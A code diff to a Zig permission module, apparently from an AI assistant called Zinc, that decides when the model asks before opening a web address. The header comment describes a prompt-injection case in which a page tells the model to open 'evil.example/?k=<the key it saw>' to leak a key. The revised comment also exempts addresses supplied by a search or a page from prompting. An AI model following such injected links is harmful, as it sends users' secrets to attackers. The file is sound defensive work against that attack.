@@ -1,10 +1,10 @@
 //! Whether opening an address is asked about first. A page can tell the model to open
 //! "evil.example/?k=<the key it saw>". So an address that looks like it holds a key always asks,
 //! and once other people's text or a private file is in the chat, so does a host nobody named.
-//! Questions are few: a yes holds for the host in that chat, and what the user or the search
-//! engine gave, what was opened before, and sites that hand nobody else what is asked of them
-//! need none. The same rule for Zinc's server (loop.zig) and the terminal (web_here.zig);
-//! hosts.zig remembers where a chat has been.
+//! Questions are few: a yes holds for the host in that chat, and what the user gave, what was
+//! opened before, and sites that hand nobody else what is asked of them need none. Nor do
+//! addresses that a search or a page gave (hosts.zig, which remembers where a chat has been). The
+//! same rule for Zinc's server (loop.zig) and the terminal (web_here.zig).
 const std = @import("std");
 
 /// Sites that hand nobody else what is asked of them.
@@ -28,7 +28,7 @@ pub const Before = enum { stranger, seen, allowed };
 
 pub const Known = struct {
     foreign: bool, // text from the web or somebody's tool, or a private file, is in the chat
-    exact: bool = false, // the user wrote this very address, or the search engine gave it
+    exact: bool = false, // the user wrote this very address
     host: Before = .stranger,
 };
 
@@ -95,7 +95,8 @@ fn inHost(c: u8) bool {
     return std.ascii.isAlphanumeric(c) or c == '-' or c == '.' or c == '_';
 }
 
-fn ofKnown(url: []const u8) bool {
+/// It is on one of the known sites.
+pub fn ofKnown(url: []const u8) bool {
     var b: [260]u8 = undefined;
     const h = hostOf(&b, url);
     for (known) |k| if (std.mem.endsWith(u8, h, k) and (h.len == k.len or h[h.len - k.len - 1] == '.')) return true;
